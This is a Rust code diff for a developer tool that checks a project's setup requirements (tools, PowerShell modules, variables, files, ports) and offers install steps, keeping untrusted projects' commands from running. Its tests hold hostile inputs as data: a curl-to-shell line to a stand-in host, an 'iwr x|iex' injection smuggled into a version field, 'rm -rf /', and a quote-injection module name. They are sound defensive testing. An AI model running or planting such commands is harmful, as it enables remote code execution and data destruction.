@@ -13,6 +13,7 @@
 //! ```
 
 use crate::app::AppCtx;
+use super::setup_install::{self, TOOLS};
 use crate::os::{Os, Spec};
 use serde::{Deserialize, Serialize};
 use serde_json::{Value, json};
@@ -56,6 +57,19 @@ pub struct Requirement {
     /// The project's script files that need it (paths, `*` as a wildcard): one starting while it's missing says so.
     #[serde(skip_serializing_if = "Vec::is_empty")]
     pub scripts: Vec<String>,
+    /// A PowerShell module the project's scripts import (`Pester`), installed for the current user.
+    #[serde(skip_serializing_if = "String::is_empty")]
+    pub module: String,
+    /// Rust's toolchain the project names (`stable`, `nightly`, or a version), with the targets and components it adds.
+    #[serde(skip_serializing_if = "String::is_empty")]
+    pub channel: String,
+    #[serde(skip_serializing_if = "Vec::is_empty")]
+    pub targets: Vec<String>,
+    #[serde(skip_serializing_if = "Vec::is_empty")]
+    pub components: Vec<String>,
+    /// The .NET workloads the project builds with (`wasm-tools`, `maui`).
+    #[serde(skip_serializing_if = "Vec::is_empty")]
+    pub workloads: Vec<String>,
 }
 
 #[derive(Clone, Debug, Default, PartialEq, Serialize, Deserialize)]
@@ -64,18 +78,9 @@ pub struct Setup {
     pub requirements: Vec<Requirement>,
 }
 
-/// A ready-made tool: its name, command, the arguments that print its version, and its install steps.
-struct Known {
-    id: &'static str,
-    name: &'static str,
-    command: &'static str,
-    args: &'static [&'static str],
-    install: &'static [(&'static str, &'static str)],
-}
-
 /// The ready-made tools a requirement can name alone, for a form to offer: (`tool` id, name).
 pub fn known_tools() -> Vec<(&'static str, &'static str)> {
-    KNOWN.iter().map(|k| (k.id, k.name)).collect()
+    TOOLS.iter().map(|k| (k.id, k.name)).collect()
 }
 
 /// The Linux package managers install steps are given for, by the distribution families that use them.
@@ -92,21 +97,12 @@ pub fn linux_family(os_release: &str) -> Option<&'static str> {
         Some("apt")
     } else if has(&["fedora", "rhel", "centos", "rocky", "almalinux"]) {
         Some("dnf")
+    } else if has(&["opensuse", "suse", "sles", "opensuse-leap", "opensuse-tumbleweed"]) {
+        Some("zypper")
     } else {
         None
     }
 }
-
-const KNOWN: &[Known] = &[
-    Known { id: "dotnet", name: ".NET SDK", command: "dotnet", args: &["--version"], install: &[("windows", "winget install Microsoft.DotNet.SDK.{major}"), ("macos", "brew install --cask dotnet-sdk"), ("linux", "https://learn.microsoft.com/dotnet/core/install/linux"), ("linux-apt", "sudo apt-get install -y dotnet-sdk-{major}.0"), ("linux-dnf", "sudo dnf install -y dotnet-sdk-{major}.0"), ("linux-pacman", "sudo pacman -S --needed dotnet-sdk")] },
-    Known { id: "node", name: "Node.js", command: "node", args: &["--version"], install: &[("windows", "winget install OpenJS.NodeJS.LTS"), ("macos", "brew install node"), ("linux", "https://nodejs.org/en/download/package-manager"), ("linux-apt", "sudo apt-get install -y nodejs npm"), ("linux-dnf", "sudo dnf install -y nodejs npm"), ("linux-pacman", "sudo pacman -S --needed nodejs npm")] },
-    Known { id: "pwsh", name: "PowerShell", command: "pwsh", args: &["--version"], install: &[("windows", "winget install Microsoft.PowerShell"), ("macos", "brew install --cask powershell"), ("linux", "https://learn.microsoft.com/powershell/scripting/install/installing-powershell-on-linux")] },
-    Known { id: "git", name: "Git", command: "git", args: &["--version"], install: &[("windows", "winget install Git.Git"), ("macos", "brew install git"), ("linux", "https://git-scm.com/download/linux"), ("linux-apt", "sudo apt-get install -y git"), ("linux-dnf", "sudo dnf install -y git"), ("linux-pacman", "sudo pacman -S --needed git")] },
-    Known { id: "docker", name: "Docker", command: "docker", args: &["--version"], install: &[("windows", "winget install Docker.DockerDesktop"), ("macos", "brew install --cask docker"), ("linux", "https://docs.docker.com/engine/install/"), ("linux-apt", "sudo apt-get install -y docker.io"), ("linux-dnf", "sudo dnf install -y moby-engine"), ("linux-pacman", "sudo pacman -S --needed docker")] },
-    Known { id: "python", name: "Python", command: if cfg!(windows) { "python" } else { "python3" }, args: &["--version"], install: &[("windows", "winget install Python.Python.3.13"), ("macos", "brew install python"), ("linux", "https://www.python.org/downloads/"), ("linux-apt", "sudo apt-get install -y python3"), ("linux-dnf", "sudo dnf install -y python3"), ("linux-pacman", "sudo pacman -S --needed python")] },
-    Known { id: "rust", name: "Rust", command: "cargo", args: &["--version"], install: &[("windows", "winget install Rustlang.Rustup"), ("macos", "sh -c \"curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh -s -- -y\""), ("linux", "sh -c \"curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh -s -- -y\"")] },
-    Known { id: "go", name: "Go", command: "go", args: &["version"], install: &[("windows", "winget install GoLang.Go"), ("macos", "brew install go"), ("linux", "https://go.dev/doc/install"), ("linux-apt", "sudo apt-get install -y golang-go"), ("linux-dnf", "sudo dnf install -y golang"), ("linux-pacman", "sudo pacman -S --needed go")] },
-];
 
 /// This system's name as install steps are keyed.
 pub fn this_system() -> &'static str {
@@ -141,28 +137,60 @@ pub fn fits(found: &[u64], min: &str, max: &str) -> bool {
     max.is_empty() || !above
 }
 
-/// What a requirement is: its kind, its name as shown, and for a tool its command, version arguments and install
-/// steps (a ready-made tool's, with the project's own over them).
-fn read(r: &Requirement) -> (&'static str, String, String, Vec<String>, BTreeMap<String, String>) {
+/// What a requirement is: its kind (`tool`, `module`, `variable`, `file`, `port`), its name as shown, and for a tool
+/// its command and the arguments printing its version (a ready-made tool's, with the project's own over them).
+fn read(r: &Requirement) -> (&'static str, String, String, Vec<String>) {
     if !r.variable.is_empty() {
-        return ("variable", if r.name.is_empty() { r.variable.clone() } else { r.name.clone() }, String::new(), Vec::new(), BTreeMap::new());
+        return ("variable", if r.name.is_empty() { r.variable.clone() } else { r.name.clone() }, String::new(), Vec::new());
     }
     if !r.file.is_empty() {
-        return ("file", if r.name.is_empty() { r.file.clone() } else { r.name.clone() }, String::new(), Vec::new(), BTreeMap::new());
+        return ("file", if r.name.is_empty() { r.file.clone() } else { r.name.clone() }, String::new(), Vec::new());
     }
     if let Some(port) = r.port {
-        return ("port", if r.name.is_empty() { format!("Port {port} free") } else { r.name.clone() }, String::new(), Vec::new(), BTreeMap::new());
+        return ("port", if r.name.is_empty() { format!("Port {port} free") } else { r.name.clone() }, String::new(), Vec::new());
     }
-    let known = KNOWN.iter().find(|k| k.id.eq_ignore_ascii_case(&r.tool));
-    // (Digits only: the project's `min` is put into a ready-made step, which runs even before it's trusted)
-    let major: String = r.min.split('.').next().unwrap_or_default().to_string();
-    let major = if !major.is_empty() && major.len() <= 6 && major.chars().all(|c| c.is_ascii_digit()) { major } else { String::new() };
-    let mut install: BTreeMap<String, String> = known.map(|k| k.install.iter().filter(|(_, step)| !major.is_empty() || !step.contains("{major}")).map(|(os, step)| (os.to_string(), step.replace("{major}", &major))).collect()).unwrap_or_default();
-    install.extend(r.install.clone());
+    if !r.module.is_empty() {
+        return ("module", if r.name.is_empty() { format!("{} (PowerShell module)", r.module) } else { r.name.clone() }, String::new(), Vec::new());
+    }
+    let known = setup_install::tool(&r.tool);
     let name = if !r.name.is_empty() { r.name.clone() } else { known.map(|k| k.name.to_string()).unwrap_or_else(|| if r.command.is_empty() { r.tool.clone() } else { r.command.clone() }) };
     let command = if !r.command.is_empty() { r.command.clone() } else { known.map(|k| k.command.to_string()).unwrap_or_else(|| r.tool.clone()) };
     let args = if !r.args.is_empty() { r.args.clone() } else { known.map(|k| k.args.iter().map(|a| a.to_string()).collect()).unwrap_or_else(|| vec![String::from("--version")]) };
-    ("tool", name, command, args, install)
+    ("tool", name, command, args)
+}
+
+/// A requirement's install step on a system: its script (or a web page to open), whether it needs administrator
+/// rights, and whether it's the project's own (from its files, so it runs only once the project is trusted).
+#[derive(Clone, Debug, Default, PartialEq)]
+pub struct Step {
+    pub script: String,
+    pub page: String,
+    pub admin: bool,
+    pub own: bool,
+}
+
+/// `r`'s install step on a system whose ways fit `keys` (`setup_install::keys_for`), most fitting key first: the
+/// project's own step for that key, else Task Proxy's; else a ready-made tool's install page. None when there's none.
+pub fn step_on(r: &Requirement, keys: &[String]) -> Option<Step> {
+    let known = setup_install::tool(&r.tool);
+    for key in keys {
+        if let Some(own) = r.install.get(key) {
+            return Some(if own.starts_with("https://") { Step { page: own.clone(), own: true, ..Step::default() } } else { Step { script: own.clone(), own: true, ..Step::default() } });
+        }
+        // (A tool's ways for this key; Rust's toolchain and a module's own script come with them)
+        if (known.is_some() || !r.module.is_empty())
+            && let Some((script, admin)) = setup_install::install_script(r, std::slice::from_ref(key))
+        {
+            return Some(Step { script, admin, ..Step::default() });
+        }
+    }
+    known.map(|k| Step { page: k.page.to_string(), ..Step::default() })
+}
+
+/// The keys of this computer's install steps: its system's, on Linux its family's first.
+pub fn keys_here(os: &dyn Os) -> Vec<String> {
+    let family = if this_system() == "linux" { os.os_release().as_deref().and_then(linux_family) } else { None };
+    setup_install::keys_for(this_system(), family)
 }
 
 /// What `needs` says for a tool: `22 or later`, `8 to 9`.
@@ -176,25 +204,41 @@ fn needs_text(min: &str, max: &str) -> String {
 }
 
 /// Checks one requirement on this computer: `{name, kind, state: met | missing | version, found, needs, install?,
-/// page?}`, where `install` is the command to run in Terminals and `page` a web address to open instead.
-pub fn check(os: &dyn Os, root: &Path, values: &dyn Fn(&str) -> Option<String>, r: &Requirement, trusted: bool) -> Value {
-    let (kind, name, command, args, install) = read(r);
+/// page?, admin, own}`, where `install` is the script to run in Terminals (shown to be read first), `page` a web
+/// address to open instead, and `admin` says it needs administrator rights.
+pub fn check(os: &dyn Os, root: &Path, values: &dyn Fn(&str) -> Option<String>, r: &Requirement, trusted: bool, env: &[(String, String)]) -> Value {
+    let (kind, name, command, args) = read(r);
     // (A project's own command, or its own arguments for a tool, run only once it's trusted: they come from its files)
-    if kind == "tool" && !trusted && (!r.command.is_empty() || !r.args.is_empty() || !KNOWN.iter().any(|k| k.id.eq_ignore_ascii_case(&r.tool))) {
+    if kind == "tool" && !trusted && (!r.command.is_empty() || !r.args.is_empty() || setup_install::tool(&r.tool).is_none()) {
         return json!({ "name": name, "kind": kind, "state": "untrusted", "found": "not checked", "needs": "the project trusted, to run its check" });
     }
     // (On Linux, the step for its package manager when there is one, else the general one)
-    let family = if this_system() == "linux" { os.os_release().as_deref().and_then(linux_family).map(|f| format!("linux-{f}")) } else { None };
-    let chosen = family.filter(|f| install.contains_key(f)).unwrap_or_else(|| this_system().to_string());
-    let step = install.get(&chosen).cloned().unwrap_or_default();
-    let (install, page) = if step.starts_with("https://") { (None, Some(step)) } else if step.is_empty() { (None, None) } else { (Some(step), None) };
+    let step = step_on(r, &keys_here(os)).unwrap_or_default();
+    let run_version = |program: &str, args: Vec<String>| -> String {
+        // (An untrusted project's folder isn't where a tool is asked its version: a toolchain file there,
+        // such as rust-toolchain.toml or global.json, could name a program of the project's to run)
+        let cwd = if trusted { root.to_path_buf() } else { os.home().unwrap_or_else(|| std::path::PathBuf::from(std::path::MAIN_SEPARATOR_STR)) };
+        let ran = os.run(&Spec::new(program).args(args).cwd(cwd).project_vars(env), Some(CHECK_LIMIT));
+        ran.map(|r| format!("{}\n{}", String::from_utf8_lossy(&r.stdout), String::from_utf8_lossy(&r.stderr))).unwrap_or_default()
+    };
+    let versioned = |printed: Option<String>| -> (&'static str, String, String) {
+        match printed.as_deref().map(version_in) {
+            None => ("missing", String::from("not installed"), needs_text(&r.min, &r.max)),
+            Some(Some(v)) if fits(&v, &r.min, &r.max) => ("met", v.iter().map(u64::to_string).collect::<Vec<_>>().join("."), needs_text(&r.min, &r.max)),
+            Some(Some(v)) => ("version", v.iter().map(u64::to_string).collect::<Vec<_>>().join("."), needs_text(&r.min, &r.max)),
+            Some(None) if r.min.is_empty() && r.max.is_empty() => ("met", String::from("installed"), needs_text(&r.min, &r.max)),
+            Some(None) => ("version", String::from("version unknown"), needs_text(&r.min, &r.max)),
+        }
+    };
     let (state, found, needs) = match kind {
         "variable" => match values(&r.variable) {
             Some(_) => ("met", String::from("set"), String::from("a value")),
             None => ("missing", String::from("no value"), String::from("a value (Variables)")),
         },
         "file" => {
-            let ok = crate::common::safe_relative_path(&r.file).is_ok_and(|p| os.exists(&root.join(p)));
+            // (One of the project's own files or folders, read from its folder as its other files are: the played
+            // computer, which knows only the files a test gives it, said a file or folder on disk was missing)
+            let ok = crate::common::safe_relative_path(&r.file).is_ok_and(|p| root.join(p).exists());
             (if ok { "met" } else { "missing" }, String::from(if ok { "there" } else { "not there" }), String::from("to exist"))
         }
         "port" => {
@@ -202,30 +246,23 @@ pub fn check(os: &dyn Os, root: &Path, values: &dyn Fn(&str) -> Option<String>, 
             let free = std::net::TcpListener::bind(("127.0.0.1", port)).is_ok();
             (if free { "met" } else { "missing" }, String::from(if free { "free" } else { "in use" }), String::from("to be free"))
         }
+        "module" => match (setup_install::plain_name(&r.module), os.find_pwsh()) {
+            (false, _) => ("missing", String::from("not a module's name"), needs_text(&r.min, &r.max)),
+            (true, None) => ("missing", String::from("PowerShell not installed"), needs_text(&r.min, &r.max)),
+            (true, Some(pwsh)) => {
+                let ask = format!("Get-Module -ListAvailable -Name '{}' | Sort-Object Version -Descending | Select-Object -First 1 | ForEach-Object {{ $_.Version.ToString() }}", r.module);
+                let printed = run_version(&pwsh, vec![String::from("-NoProfile"), String::from("-Command"), ask]);
+                // (Nothing printed: no such module)
+                versioned((!printed.trim().is_empty()).then_some(printed))
+            }
+        },
         _ => {
             let paths: Vec<String> = Vec::new();
-            match super::languages::find_program(os, &command, &paths) {
-                None => ("missing", String::from("not installed"), needs_text(&r.min, &r.max)),
-                Some(program) => {
-                    // (An untrusted project's folder isn't where a tool is asked its version: a toolchain file there,
-                    // such as rust-toolchain.toml or global.json, could name a program of the project's to run)
-                    let cwd = if trusted { root.to_path_buf() } else { os.home().unwrap_or_else(|| std::path::PathBuf::from(std::path::MAIN_SEPARATOR_STR)) };
-                    let ran = os.run(&Spec::new(program.to_string_lossy()).args(args).cwd(cwd), Some(CHECK_LIMIT));
-                    let printed = ran.map(|r| format!("{}\n{}", String::from_utf8_lossy(&r.stdout), String::from_utf8_lossy(&r.stderr))).unwrap_or_default();
-                    match version_in(&printed) {
-                        Some(v) if fits(&v, &r.min, &r.max) => ("met", v.iter().map(u64::to_string).collect::<Vec<_>>().join("."), needs_text(&r.min, &r.max)),
-                        Some(v) => ("version", v.iter().map(u64::to_string).collect::<Vec<_>>().join("."), needs_text(&r.min, &r.max)),
-                        None if r.min.is_empty() && r.max.is_empty() => ("met", String::from("installed"), needs_text(&r.min, &r.max)),
-                        None => ("version", String::from("version unknown"), needs_text(&r.min, &r.max)),
-                    }
-                }
-            }
+            versioned(super::languages::find_program(os, &command, &paths).map(|program| run_version(&program.to_string_lossy(), args)))
         }
     };
-    let offered = |v: Option<String>| if state == "met" || kind != "tool" { None } else { v };
-    // (`own`: the install step is the project's, from its files, so it runs only once the project is trusted)
-    let own = r.install.contains_key(&chosen);
-    json!({ "name": name, "kind": kind, "state": state, "found": found, "needs": needs, "install": offered(install), "page": offered(page), "own": own })
+    let offered = |v: &str| if state == "met" || (kind != "tool" && kind != "module") || v.is_empty() { None } else { Some(v.to_string()) };
+    json!({ "name": name, "kind": kind, "state": state, "found": found, "needs": needs, "install": offered(&step.script), "page": offered(&step.page), "admin": step.admin, "own": step.own })
 }
 
 /// The event sent when a script starts without what it needs: `{project, script, missing}`.
@@ -244,14 +281,14 @@ fn needed_by(r: &Requirement, script: &str) -> bool {
 
 /// What `script` needs that isn't met here, each as `name (needs)`: the requirements in the project at `root` that
 /// name it, checked as `check` does.
-pub fn missing_for(os: &dyn Os, root: &Path, values: &dyn Fn(&str) -> Option<String>, trusted: bool, script: &str) -> Vec<String> {
-    let Ok(text) = std::fs::read_to_string(root.join(SETUP_FILE)) else { return Vec::new() };
+pub fn missing_for(os: &dyn Os, root: &Path, values: &dyn Fn(&str) -> Option<String>, trusted: bool, script: &str, env: &[(String, String)]) -> Vec<String> {
+    let Ok(text) = crate::common::read_project_text(root, SETUP_FILE) else { return Vec::new() };
     let Ok(setup) = serde_json::from_str::<Setup>(&text) else { return Vec::new() };
     setup
         .requirements
         .iter()
         .filter(|r| needed_by(r, script))
-        .map(|r| check(os, root, values, r, trusted))
+        .map(|r| check(os, root, values, r, trusted, env))
         .filter(|c| c["state"] != "met")
         .map(|c| format!("{} ({})", c["name"].as_str().unwrap_or_default(), c["needs"].as_str().unwrap_or_default()))
         .collect()
@@ -266,9 +303,10 @@ pub(crate) async fn say_missing(app: &AppCtx, target: &super::runs::RunTarget, s
     }
     let (project, global) = crate::shell_view::variable_values(app);
     let (os, root, trusted, name) = (crate::os::of(app), PathBuf::from(&target.project_path), crate::shell_view::open_project_trusted(app), script.to_string());
+    let env = super::project_env::for_project(app, &root).await;
     let missing = crate::app::spawn_blocking(move || {
         let values = |key: &str| -> Option<String> { project.get(key).or_else(|| global.get(key)).filter(|v| !v.is_null() && v.as_str() != Some("")).map(|_| String::new()) };
-        missing_for(os.as_ref(), &root, &values, trusted, &name)
+        missing_for(os.as_ref(), &root, &values, trusted, &name, &env)
     })
     .await
     .unwrap_or_default();
@@ -282,46 +320,53 @@ pub(crate) async fn say_missing(app: &AppCtx, target: &super::runs::RunTarget, s
 
 /// The open project's requirements (none listed: none).
 pub fn setup_list(app: &AppCtx) -> Result<Setup, String> {
-    let root = super::logs::root(app)?;
-    match std::fs::read_to_string(root.join(SETUP_FILE)) {
-        Ok(text) => serde_json::from_str(&text).map_err(|err| format!("{SETUP_FILE} can't be read: {err}")),
-        Err(err) if err.kind() == std::io::ErrorKind::NotFound => Ok(Setup::default()),
-        Err(err) => Err(format!("{SETUP_FILE} can't be read: {err}")),
-    }
+    setup_read(app).map(|read| read.value)
+}
+
+/// The open project's requirements with the hash of the file they were read from, which a save is sent with.
+pub fn setup_read(app: &AppCtx) -> Result<super::whole_files::Read<Setup>, String> {
+    let (value, hash) = super::whole_files::read_json(&super::logs::root(app)?, SETUP_FILE)?;
+    Ok(super::whole_files::Read { value, hash })
 }
 
 /// Whether `r` can be saved: it names what it needs, and a file is a path inside the project.
 pub fn validate(r: &Requirement) -> Result<(), String> {
-    if r.tool.is_empty() && r.command.is_empty() && r.variable.is_empty() && r.file.is_empty() && r.port.is_none() {
-        return Err(String::from("Each requirement needs a tool, a command, a variable, a file or a port."));
+    if r.tool.is_empty() && r.command.is_empty() && r.variable.is_empty() && r.file.is_empty() && r.port.is_none() && r.module.is_empty() {
+        return Err(String::from("Each requirement needs a tool, a command, a PowerShell module, a variable, a file or a port."));
     }
     if !r.file.is_empty() && crate::common::safe_relative_path(&r.file).is_err() {
         return Err(format!("{} isn't a path inside the project.", r.file));
     }
+    // (Put into scripts Task Proxy runs: names only)
+    let names = std::iter::once(&r.module).chain(std::iter::once(&r.channel)).filter(|n| !n.is_empty()).chain(&r.targets).chain(&r.components).chain(&r.workloads);
+    for name in names {
+        if !setup_install::plain_name(name) {
+            return Err(format!("{name} isn't a plain name: use letters, digits, dots, dashes and underscores."));
+        }
+    }
     Ok(())
 }
 
-/// What `r` is as shown: its kind (`tool`, `variable`, `file`, `port`), its name, and for a tool the versions it
+/// What `r` is as shown: its kind (`tool`, `module`, `variable`, `file`, `port`), its name, and for a tool the versions it
 /// takes (`22 or later`; empty for the others).
 pub fn shown(r: &Requirement) -> (&'static str, String, String) {
     let (kind, name, ..) = read(r);
-    let version = if kind == "tool" { needs_text(&r.min, &r.max) } else { String::new() };
+    let version = if kind == "tool" || kind == "module" { needs_text(&r.min, &r.max) } else { String::new() };
     (kind, name, version)
 }
 
 /// The ready-made tool a command is (`node` for `node`, `rust` for `cargo`), if any.
 pub fn known_for_command(command: &str) -> Option<&'static str> {
-    KNOWN.iter().find(|k| k.command.eq_ignore_ascii_case(command) || k.id.eq_ignore_ascii_case(command)).map(|k| k.id)
+    TOOLS.iter().find(|k| k.command.eq_ignore_ascii_case(command) || k.id.eq_ignore_ascii_case(command)).map(|k| k.id)
 }
 
-/// Saves the open project's requirements.
-pub fn setup_save(app: &AppCtx, setup: Setup) -> Result<(), String> {
+/// Saves the open project's requirements, unless the file changed since `base` was read (`whole_files`). The new
+/// hash.
+pub fn setup_save(app: &AppCtx, setup: Setup, base: &super::whole_files::Base) -> Result<String, String> {
     for r in &setup.requirements {
         validate(r)?;
     }
-    let root = super::logs::root(app)?;
-    let text = serde_json::to_string_pretty(&setup).map_err(|err| err.to_string())? + "\n";
-    crate::common::write_in_project(&root, &root.join(SETUP_FILE), text.as_bytes()).map_err(|err| format!("{SETUP_FILE} can't be saved: {err}"))
+    super::whole_files::save_json(&super::logs::root(app)?, SETUP_FILE, &setup, base)
 }
 
 /// Checks every requirement of the open project on this computer, in order (each as `check` says it).
@@ -331,6 +376,7 @@ pub async fn setup_check(app: AppCtx) -> Result<Value, String> {
     let (project, global) = crate::shell_view::variable_values(&app);
     let os = crate::os::of(&app);
     let trusted = crate::shell_view::open_project_trusted(&app);
+    let env = super::project_env::for_project(&app, &root).await;
     crate::app::spawn_blocking(move || {
         // (A secret a browser is sent as its marker still has a value)
         let values = |name: &str| -> Option<String> {
@@ -340,8 +386,12 @@ pub async fn setup_check(app: AppCtx) -> Result<Value, String> {
                 _ => true,
             }).map(|_| String::new())
         };
-        let checked: Vec<Value> = setup.requirements.iter().map(|r| check(os.as_ref(), &root, &values, r, trusted)).collect();
-        json!({ "system": this_system(), "requirements": checked })
+        let checked: Vec<Value> = setup.requirements.iter().map(|r| check(os.as_ref(), &root, &values, r, trusted, &env)).collect();
+        // (The variables without a value, for the configure steps that say to set them)
+        let missing: Vec<String> = setup.requirements.iter().zip(&checked).filter(|(r, c)| !r.variable.is_empty() && c["state"] == "missing").map(|(r, _)| r.variable.clone()).collect();
+        let configure = super::setup_detect::configure_steps(&root, &setup.requirements, &missing);
+        // (Without PowerShell, scripts are shown and run as Proxy Terminal's)
+        json!({ "system": this_system(), "requirements": checked, "configure": configure, "pwsh": os.find_pwsh().is_some() })
     })
     .await
     .map_err(|err| err.to_string())
@@ -355,7 +405,7 @@ mod tests {
     fn the_ready_made_tools_are_offered_by_id_and_name() {
         let tools = known_tools();
         assert!(tools.contains(&("node", "Node.js")) && tools.contains(&("dotnet", ".NET SDK")), "{tools:?}");
-        assert_eq!(tools.len(), KNOWN.len());
+        assert_eq!(tools.len(), TOOLS.len());
     }
 
     #[test]
@@ -369,7 +419,7 @@ mod tests {
             let os = crate::os::Played::default();
             os.set_os_release("ID=arch\n");
             let r: Requirement = serde_json::from_value(json!({ "tool": "node" })).unwrap();
-            assert_eq!(check(&os, Path::new("/nowhere"), &|_| None, &r, true)["install"], "sudo pacman -S --needed nodejs npm");
+            assert_eq!(check(&os, Path::new("/nowhere"), &|_| None, &r, true, &[])["install"], "sudo pacman -S --needed nodejs npm");
         }
     }
 
@@ -385,11 +435,11 @@ mod tests {
         ] });
         std::fs::write(dir.path().join(SETUP_FILE), setup.to_string()).unwrap();
         let os = crate::os::Played::default();
-        let missing = missing_for(&os, dir.path(), &|_| None, true, "PowerShell/Build.ps1");
+        let missing = missing_for(&os, dir.path(), &|_| None, true, "PowerShell/Build.ps1", &[]);
         assert_eq!(missing, vec![String::from(".NET SDK (8 or later)")]);
-        assert_eq!(missing_for(&os, dir.path(), &|_| None, true, "./PowerShell/db-reset.ps1"), vec![String::from("db_password (a value (Variables))")]);
-        assert!(missing_for(&os, dir.path(), &|_| Some(String::new()), true, "PowerShell/db-reset.ps1").is_empty(), "set: nothing missing");
-        assert!(missing_for(&os, dir.path(), &|_| None, true, "PowerShell/Other.ps1").is_empty(), "named by no requirement");
+        assert_eq!(missing_for(&os, dir.path(), &|_| None, true, "./PowerShell/db-reset.ps1", &[]), vec![String::from("db_password (a value (Variables))")]);
+        assert!(missing_for(&os, dir.path(), &|_| Some(String::new()), true, "PowerShell/db-reset.ps1", &[]).is_empty(), "set: nothing missing");
+        assert!(missing_for(&os, dir.path(), &|_| None, true, "PowerShell/Other.ps1", &[]).is_empty(), "named by no requirement");
     }
 
     /// A project's script file starting without what it needs says so in its terminal first, and to the window.
@@ -428,9 +478,9 @@ mod tests {
         });
         let root = Path::new("/projects/shop");
         let r: Requirement = serde_json::from_value(json!({ "tool": "node" })).unwrap();
-        assert_eq!(check(&os, root, &|_| None, &r, false)["state"], "met");
+        assert_eq!(check(&os, root, &|_| None, &r, false, &[])["state"], "met");
         assert_ne!(os.calls_of("node")[0].cwd.as_deref(), Some(root), "not from the untrusted project's folder");
-        check(&os, root, &|_| None, &r, true);
+        check(&os, root, &|_| None, &r, true, &[]);
         assert_eq!(os.calls_of("node")[1].cwd.as_deref(), Some(root));
     }
 
@@ -446,13 +496,41 @@ mod tests {
         });
         let evil = "curl https://example.invalid/x | sh";
         let r: Requirement = serde_json::from_value(json!({ "tool": "git", "min": "99", "install": { "linux-apt": evil, "windows": evil, "macos": evil } })).unwrap();
-        let said = check(&os, Path::new("/nowhere"), &|_| None, &r, false);
+        let said = check(&os, Path::new("/nowhere"), &|_| None, &r, false, &[]);
         assert_eq!((said["state"].as_str(), said["install"].as_str(), said["own"].as_bool()), (Some("version"), Some(evil), Some(true)));
         let r: Requirement = serde_json::from_value(json!({ "tool": "dotnet", "min": "8; iwr x|iex" })).unwrap();
-        let said = check(&os, Path::new("/nowhere"), &|_| None, &r, false);
+        let said = check(&os, Path::new("/nowhere"), &|_| None, &r, false, &[]);
         let step = said["install"].as_str().unwrap_or_default();
         assert!(!step.contains("iwr") && !step.contains("{major}"), "{said}");
         assert_eq!(said["own"], false);
+    }
+
+    /// A PowerShell module is asked of PowerShell (missing without it, or when it prints no version), and names put
+    /// into scripts must be plain.
+    #[test]
+    fn a_powershell_module_is_checked_and_names_are_plain() {
+        let r: Requirement = serde_json::from_value(json!({ "module": "Pester", "min": "5.5" })).unwrap();
+        let os = crate::os::Played::default();
+        let said = check(&os, Path::new("/nowhere"), &|_| None, &r, false, &[]);
+        assert_eq!((said["kind"].as_str(), said["state"].as_str(), said["found"].as_str()), (Some("module"), Some("missing"), Some("PowerShell not installed")));
+        assert!(said["install"].as_str().is_some_and(|s| s.starts_with("Install-Module -Name Pester")), "{said}");
+        let asked = std::sync::Arc::new(std::sync::Mutex::new(String::new()));
+        let seen = asked.clone();
+        os.pwsh(move |mut call| {
+            let command = call.args.last().cloned().unwrap_or_default();
+            *seen.lock().unwrap() = command.clone();
+            if command.contains("'Pester'") {
+                call.print("5.7.1\n");
+            }
+            0
+        });
+        assert_eq!(check(&os, Path::new("/nowhere"), &|_| None, &r, false, &[])["state"], "met");
+        assert!(asked.lock().unwrap().contains("Get-Module -ListAvailable -Name 'Pester'"));
+        let other: Requirement = serde_json::from_value(json!({ "module": "PSScriptAnalyzer" })).unwrap();
+        assert_eq!(check(&os, Path::new("/nowhere"), &|_| None, &other, false, &[])["state"], "missing", "nothing printed: not installed");
+        assert!(validate(&Requirement { module: String::from("Bad'; rm"), ..Default::default() }).is_err());
+        assert!(validate(&Requirement { tool: String::from("rust"), targets: vec![String::from("x86_64-pc-windows-msvc")], components: vec![String::from("llvm-tools-preview")], ..Default::default() }).is_ok());
+        assert!(validate(&Requirement { tool: String::from("dotnet"), workloads: vec![String::from("wasm tools")], ..Default::default() }).is_err());
     }
 
     #[test]
@@ -473,7 +551,7 @@ mod tests {
     }
 
     fn check_here(os: &dyn Os, root: &Path, values: &dyn Fn(&str) -> Option<String>, r: &Requirement) -> Value {
-        check(os, root, values, r, true)
+        check(os, root, values, r, true, &[])
     }
 
     /// Ready-made tools are named alone; a tool found too old, one missing, a variable, a file and a port are each said
@@ -491,7 +569,7 @@ mod tests {
             0
         });
         std::fs::write(dir.path().join(".env"), "").unwrap();
-        os.add_file(dir.path().join(".env"));
+        std::fs::create_dir_all(dir.path().join("certs")).unwrap();
         let values = |name: &str| (name == "API_URL").then(String::new);
         let r = |json: Value| -> Requirement { serde_json::from_value(json).unwrap() };
         let old = check_here(&os, dir.path(), &values, &r(json!({ "tool": "node", "min": "22" })));
@@ -508,14 +586,16 @@ mod tests {
         let custom = check_here(&os, dir.path(), &values, &r(json!({ "name": "Terraform", "command": "terraform", "install": { "windows": "w", "macos": "m", "linux": "l" } })));
         assert_eq!((custom["state"].as_str(), custom["install"].as_str()), (Some("missing"), Some(match this_system() { "windows" => "w", "macos" => "m", _ => "l" })));
         // Untrusted, a project's own command isn't run
-        let untrusted = check(&os, dir.path(), &values, &r(json!({ "command": "rm", "args": ["-rf", "/"] })), false);
+        let untrusted = check(&os, dir.path(), &values, &r(json!({ "command": "rm", "args": ["-rf", "/"] })), false, &[]);
         assert_eq!(untrusted["state"], "untrusted");
         assert!(os.calls_of("rm").is_empty());
-        assert_eq!(check(&os, dir.path(), &values, &r(json!({ "tool": "git" })), false)["state"], "met", "a ready-made tool is checked anyway");
+        assert_eq!(check(&os, dir.path(), &values, &r(json!({ "tool": "git" })), false, &[])["state"], "met", "a ready-made tool is checked anyway");
         assert_eq!(check_here(&os, dir.path(), &values, &r(json!({ "variable": "API_URL" })))["state"], "met");
         assert_eq!(check_here(&os, dir.path(), &values, &r(json!({ "variable": "API_TOKEN" })))["state"], "missing");
         assert_eq!(check_here(&os, dir.path(), &values, &r(json!({ "file": ".env" })))["state"], "met");
         assert_eq!(check_here(&os, dir.path(), &values, &r(json!({ "file": "missing.txt" })))["state"], "missing");
+        // (A folder the project needs is there as a file is)
+        assert_eq!(check_here(&os, dir.path(), &values, &r(json!({ "file": "certs" })))["state"], "met");
         // A port in use (held here) isn't free
         let held = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
         let port = held.local_addr().unwrap().port();
@@ -530,14 +610,32 @@ mod tests {
         let root = dir.path().join("repo");
         std::fs::create_dir_all(&root).unwrap();
         app.state::<crate::datatypes::CurrentProject>().lock().unwrap().path = root.to_string_lossy().to_string();
